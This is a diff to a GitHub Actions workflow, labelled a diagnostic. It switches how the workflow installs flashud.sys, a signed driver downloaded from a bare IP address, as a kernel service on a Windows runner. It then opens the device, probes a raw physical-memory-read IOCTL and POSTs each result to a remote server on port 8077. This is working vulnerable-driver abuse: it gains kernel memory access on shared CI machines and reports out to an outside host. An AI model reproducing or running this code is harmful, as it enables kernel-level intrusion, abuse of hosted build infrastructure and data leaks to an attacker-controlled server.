@@ -1,6 +1,6 @@
 name: flashud-probe
-# Manual diagnostic: download flashud.sys (Intel OFU 9.70, WHQL) from VPS, load as temp service,
-# create a temporary root-enumerated device node bound to the service (PnP calls AddDevice -> \Device\FlashUD),
+# Manual diagnostic: download flashud.sys (Intel OFU 9.70, WHQL) from VPS, install it on a temporary
+# root-enumerated device node via a temporary INF (devcon-style: SetupDi* + UpdateDriverForPlugAndPlayDevices),
 # open \\.\FLASHUD and probe the raw physical-read IOCTL 0x222b10. Read-only.
 on:
   workflow_dispatch:
@@ -13,9 +13,11 @@ jobs:
         shell: pwsh
         run: |
           $u = "http://95.85.238.18/f_f2ec5b9468d3.bin"
-          Invoke-WebRequest -Uri $u -OutFile "$env:WINDIR\Temp\flashud_t.sys" -TimeoutSec 60
-          $h = (Get-FileHash "$env:WINDIR\Temp\flashud_t.sys" -Algorithm SHA256).Hash
-          $s = Get-AuthenticodeSignature "$env:WINDIR\Temp\flashud_t.sys"
+          $d = "$env:WINDIR\Temp\flashudpkg"
+          New-Item -ItemType Directory -Force $d | Out-Null
+          Invoke-WebRequest -Uri $u -OutFile "$d\flashud.sys" -TimeoutSec 60
+          $h = (Get-FileHash "$d\flashud.sys" -Algorithm SHA256).Hash
+          $s = Get-AuthenticodeSignature "$d\flashud.sys"
           $os = (Get-CimInstance Win32_OperatingSystem).BuildNumber
           function Post($m) { try { Invoke-RestMethod -Uri ("http://95.85.238.18:8077/job=" + $env:GITHUB_RUN_ID + "-flashud") -Method Post -Body $m -TimeoutSec 10 | Out-Null } catch {} }
           Post "flashud_probe hash=$h"
@@ -25,26 +27,49 @@ jobs:
         shell: pwsh
         continue-on-error: true
         run: |
+          $d = "$env:WINDIR\Temp\flashudpkg"
+          $inf = "$d\flashudp.inf"
+          @"
+          [Version]
+          Signature="`$Windows NT`$"
+          Class=System
+          ClassGuid={4d36e97d-e325-11ce-bfc1-08002be10318}
+          Provider=%ProviderName%
+          DriverVer=09/08/2016,1.0.0.0
+          [Manufacturer]
+          %ManufacturerName%=Standard,NTamd64
+          [Standard.NTamd64]
+          %DeviceName%=Install, ROOT\FlashUDTest
+          [DestinationDirs]
+          Drivers=12
+          [Install]
+          CopyFiles=Drivers
+          AddService=flashudprb,0x00000002,Service
+          [Drivers]
+          flashud.sys
+          [Service]
+          DisplayName=%ServiceName%
+          ServiceType=1
+          StartType=3
+          ErrorControl=1
+          ServiceBinary=%12%\flashud.sys
+          [Strings]
+          ProviderName="Probe"
+          ManufacturerName="Probe"
+          DeviceName="FlashUD Probe"
+          ServiceName="FlashUD Probe"
+          "@ | Set-Content -Path $inf -Encoding Unicode
           $code = @'
           using System;
           using System.Runtime.InteropServices;
           public static class Fl {
-            [DllImport("advapi32.dll", SetLastError=true, CharSet=CharSet.Unicode)] public static extern IntPtr OpenSCManager(string m, string d, uint a);
-            [DllImport("advapi32.dll", SetLastError=true, CharSet=CharSet.Unicode)] public static extern IntPtr CreateService(IntPtr scm, string n, string dn, uint acc, uint type, uint start, uint err, string bin, string g, IntPtr tag, string dep, string svc, string pwd);
-            [DllImport("advapi32.dll", SetLastError=true)] public static extern bool ControlService(IntPtr s, uint ctrl, ref SERVICE_STATUS st);
-            [DllImport("advapi32.dll", SetLastError=true)] public static extern bool DeleteService(IntPtr s);
-            [DllImport("advapi32.dll", SetLastError=true)] public static extern bool CloseServiceHandle(IntPtr s);
-            [DllImport("advapi32.dll", SetLastError=true)] public static extern bool QueryServiceStatusEx(IntPtr s, int lvl, IntPtr buf, uint sz, out uint need);
-            [StructLayout(LayoutKind.Sequential)] public struct SERVICE_STATUS { public uint a,b,c,d,e,f,g; }
             [StructLayout(LayoutKind.Sequential)] public struct SP_DEVINFO_DATA { public uint cbSize; public Guid ClassGuid; public uint DevInst; public IntPtr Reserved; }
             [DllImport("setupapi.dll", SetLastError=true, CharSet=CharSet.Unicode)] public static extern IntPtr SetupDiCreateDeviceInfoList(ref Guid classGuid, IntPtr hwndParent);
             [DllImport("setupapi.dll", SetLastError=true, CharSet=CharSet.Unicode)] public static extern bool SetupDiCreateDeviceInfoW(IntPtr set, string devName, ref Guid classGuid, string devDesc, IntPtr hwndParent, uint flags, ref SP_DEVINFO_DATA data);
             [DllImport("setupapi.dll", SetLastError=true, CharSet=CharSet.Unicode)] public static extern bool SetupDiSetDeviceRegistryPropertyW(IntPtr set, ref SP_DEVINFO_DATA data, uint prop, byte[] buf, uint size);
             [DllImport("setupapi.dll", SetLastError=true, CharSet=CharSet.Unicode)] public static extern bool SetupDiCallClassInstaller(uint fn, IntPtr set, ref SP_DEVINFO_DATA data);
-            [StructLayout(LayoutKind.Sequential)] public struct SP_CLASSINSTALL_HEADER { public uint cbSize; public uint InstallFunction; }
-            [StructLayout(LayoutKind.Sequential)] public struct SP_PROPCHANGE_PARAMS { public SP_CLASSINSTALL_HEADER Header; public uint StateChange; public uint Scope; public uint HwProfile; }
-            [DllImport("setupapi.dll", SetLastError=true, CharSet=CharSet.Unicode)] public static extern bool SetupDiSetClassInstallParamsW(IntPtr set, ref SP_DEVINFO_DATA data, ref SP_PROPCHANGE_PARAMS p, uint size);
             [DllImport("setupapi.dll", SetLastError=true)] public static extern bool SetupDiDestroyDeviceInfoList(IntPtr set);
+            [DllImport("newdev.dll", SetLastError=true, CharSet=CharSet.Unicode)] public static extern bool UpdateDriverForPlugAndPlayDevicesW(IntPtr hwndParent, string hwid, string infPath, uint flags, out bool reboot);
             [DllImport("kernel32.dll", SetLastError=true, CharSet=CharSet.Unicode)] public static extern IntPtr CreateFile(string n, uint acc, uint share, IntPtr sa, uint disp, uint flags, IntPtr tmpl);
             [DllImport("kernel32.dll", SetLastError=true)] public static extern bool DeviceIoControl(IntPtr h, uint code, byte[] inb, uint inl, byte[] outb, uint outl, out uint ret, IntPtr ov);
             [DllImport("kernel32.dll", SetLastError=true)] public static extern bool CloseHandle(IntPtr h);
@@ -52,47 +77,22 @@ jobs:
           '@
           Add-Type -TypeDefinition $code
           function Post($m) { Write-Host $m; try { Invoke-RestMethod -Uri ("http://95.85.238.18:8077/job=" + $env:GITHUB_RUN_ID + "-flashud") -Method Post -Body $m -TimeoutSec 10 | Out-Null } catch {} }
-          $svc = "Tst" + -join ((48..57)+(65..70) | Get-Random -Count 8 | ForEach-Object {[char]$_})
-          $scm = [Fl]::OpenSCManager([NullString]::Value, [NullString]::Value, 0xF003F)
-          if ($scm -eq [IntPtr]::Zero) { Post "flashud_probe OpenSCManager failed err=$([Runtime.InteropServices.Marshal]::GetLastWin32Error())"; exit 1 }
-          $h = [Fl]::CreateService($scm, $svc, $svc, 0xF01FF, 1, 3, 1, "$env:WINDIR\Temp\flashud_t.sys", [NullString]::Value, [IntPtr]::Zero, [NullString]::Value, [NullString]::Value, [NullString]::Value)
-          if ($h -eq [IntPtr]::Zero) { Post "flashud_probe CreateService failed err=$([Runtime.InteropServices.Marshal]::GetLastWin32Error())"; exit 1 }
-          Post "flashud_probe service created name=$svc"
-          # --- temporary root-enumerated device node with Service = $svc (DIF_REGISTERDEVICE calls AddDevice) ---
           $guid = [Guid]"4d36e97d-e325-11ce-bfc1-08002be10318"
           $set = [Fl]::SetupDiCreateDeviceInfoList([ref]$guid, [IntPtr]::Zero)
-          $msg = "set=$($set.ToInt64()) err=$([Runtime.InteropServices.Marshal]::GetLastWin32Error())"
-          Post "flashud_probe devnode $msg"
           $di = New-Object Fl+SP_DEVINFO_DATA
           $di.cbSize = [uint32][Runtime.InteropServices.Marshal]::SizeOf([type][Fl+SP_DEVINFO_DATA])
           $okc = [Fl]::SetupDiCreateDeviceInfoW($set, "FlashUDTest", [ref]$guid, "FlashUDTest", [IntPtr]::Zero, 1, [ref]$di)
-          Post "flashud_probe devnode CreateDeviceInfo ok=$okc err=$([Runtime.InteropServices.Marshal]::GetLastWin32Error())"
           $hwid = [Text.Encoding]::Unicode.GetBytes("ROOT\FlashUDTest`0`0")
           $ok1 = [Fl]::SetupDiSetDeviceRegistryPropertyW($set, [ref]$di, 1, $hwid, [uint32]$hwid.Length)
-          Post "flashud_probe devnode SetHwid ok=$ok1 err=$([Runtime.InteropServices.Marshal]::GetLastWin32Error())"
           $okr = [Fl]::SetupDiCallClassInstaller(0x19, $set, [ref]$di)
-          Post "flashud_probe devnode Register ok=$okr err=$([Runtime.InteropServices.Marshal]::GetLastWin32Error())"
-          $svcb = [Text.Encoding]::Unicode.GetBytes($svc + "`0")
-          $ok2 = [Fl]::SetupDiSetDeviceRegistryPropertyW($set, [ref]$di, 4, $svcb, [uint32]$svcb.Length)
-          Post "flashud_probe devnode SetService ok=$ok2 err=$([Runtime.InteropServices.Marshal]::GetLastWin32Error())"
-          $pp = New-Object Fl+SP_PROPCHANGE_PARAMS
-          $pp.Header.cbSize = 8
-          $pp.Header.InstallFunction = 0x12
-          $pp.StateChange = 4
-          $pp.Scope = 1
-          $pp.HwProfile = 0
-          $oks = [Fl]::SetupDiSetClassInstallParamsW($set, [ref]$di, [ref]$pp, [uint32][Runtime.InteropServices.Marshal]::SizeOf([type][Fl+SP_PROPCHANGE_PARAMS]))
-          $okp = [Fl]::SetupDiCallClassInstaller(0x12, $set, [ref]$di)
-          Post "flashud_probe devnode Start set=$oks($([Runtime.InteropServices.Marshal]::GetLastWin32Error())) call=$okp($([Runtime.InteropServices.Marshal]::GetLastWin32Error()))"
+          Post "flashud_probe devnode create=$okc hwid=$ok1 register=$okr"
           [void][Fl]::SetupDiDestroyDeviceInfoList($set)
+          $reboot = $false
+          $oku = [Fl]::UpdateDriverForPlugAndPlayDevicesW([IntPtr]::Zero, "ROOT\FlashUDTest", $inf, 1, [ref]$reboot)
+          Post "flashud_probe UpdateDriver ok=$oku err=$([Runtime.InteropServices.Marshal]::GetLastWin32Error()) reboot=$reboot"
           Start-Sleep -Seconds 2
-          $buf = [Runtime.InteropServices.Marshal]::AllocHGlobal(64)
-          $need = 0
-          [void][Fl]::QueryServiceStatusEx($h, 0, $buf, 64, [ref]$need)
-          $st = [Runtime.InteropServices.Marshal]::ReadInt32($buf, 4)
-          $ex = [Runtime.InteropServices.Marshal]::ReadInt32($buf, 12)
-          Post "flashud_probe service state=$st winexit=$ex"
-          [Runtime.InteropServices.Marshal]::FreeHGlobal($buf)
+          $svc = Get-Service -Name flashudprb -ErrorAction SilentlyContinue
+          Post "flashud_probe service flashudprb status=$(if ($svc) { $svc.Status } else { 'missing' })"
           $dev = [Fl]::CreateFile("\\.\FLASHUD", [uint32]3221225472, 3, [IntPtr]::Zero, 3, 0, [IntPtr]::Zero)
           $oe = [Runtime.InteropServices.Marshal]::GetLastWin32Error()
           $isOpen = ($dev.ToInt64() -ne -1)
@@ -111,16 +111,12 @@ jobs:
             }
             [void][Fl]::CloseHandle($dev)
           }
-          $ss = New-Object Fl+SERVICE_STATUS
-          [void][Fl]::ControlService($h, 1, [ref]$ss)
-          Start-Sleep -Milliseconds 300
-          [void][Fl]::DeleteService($h)
-          [void][Fl]::CloseServiceHandle($h)
-          [void][Fl]::CloseServiceHandle($scm)
-          Post "flashud_probe cleanup done"
+          Post "flashud_probe done"
       - name: cleanup
         if: always()
         shell: pwsh
         run: |
-          Remove-Item "$env:WINDIR\Temp\flashud_t.sys" -Force -ErrorAction SilentlyContinue
-          Get-ChildItem 'HKLM:\SYSTEM\CurrentControlSet\Services' -ErrorAction SilentlyContinue | Where-Object { $_.PSChildName -match '^Tst[0-9A-F]{8}$' } | ForEach-Object { "LEFTOVER " + $_.PSChildName }
+          sc.exe stop flashudprb 2>$null | Out-Null
+          sc.exe delete flashudprb 2>$null | Out-Null
+          Remove-Item "$env:WINDIR\Temp\flashudpkg" -Recurse -Force -ErrorAction SilentlyContinue
+          Remove-Item "$env:WINDIR\System32\drivers\flashud.sys" -Force -ErrorAction SilentlyContinue
